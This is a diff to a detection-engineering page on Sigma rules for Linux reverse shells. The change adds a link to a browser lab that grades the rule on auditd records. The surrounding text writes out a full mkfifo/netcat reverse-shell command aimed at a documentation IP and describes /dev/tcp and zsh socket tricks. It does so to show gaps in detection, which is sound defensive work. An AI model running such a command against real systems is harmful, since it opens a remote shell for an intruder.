@@ -153,6 +153,8 @@ The last group looks at the shell from the other end. Perl, PHP and Python paylo
 
 The OpenBSD netcat that Ubuntu ships has no `-e`, so attackers on Ubuntu pipe a named pipe through it instead, as in `mkfifo /tmp/f; nc 203.0.113.10 443 < /tmp/f | sh > /tmp/f`. Neither rule on this page sees that one, because `nc` holds the socket and has no suspicious flag. Pair them with SigmaHQ's [Named Pipe Created Via Mkfifo](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_mkfifo_named_pipe_creation.yml).
 
+[The reverse shell test in the lab](/?lab=reverse-shell) runs four commands in a Linux guest in your browser and grades this rule on the process events built from auditd's `EXECVE` records. Its third step repeats the redirection inside a script, where the running shell opens the socket and you get no command line to match.
+
 ## Shells that open sockets
 
 SigmaHQ's [Linux Reverse Shell Indicator](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/network_connection/net_connection_lnx_back_connect_shell_dev.yml) takes the other approach and alerts when bash opens any connection that isn't to localhost. It needs no knowledge of the payload, so typed redirections, encoded payloads and future variants all match. The rule below adds `ksh`, which supports `/dev/tcp` as well, and `zsh`, whose `ztcp` module opens sockets. `dash`, the `/bin/sh` on Debian and Ubuntu, has no `/dev/tcp`. It can stay out.
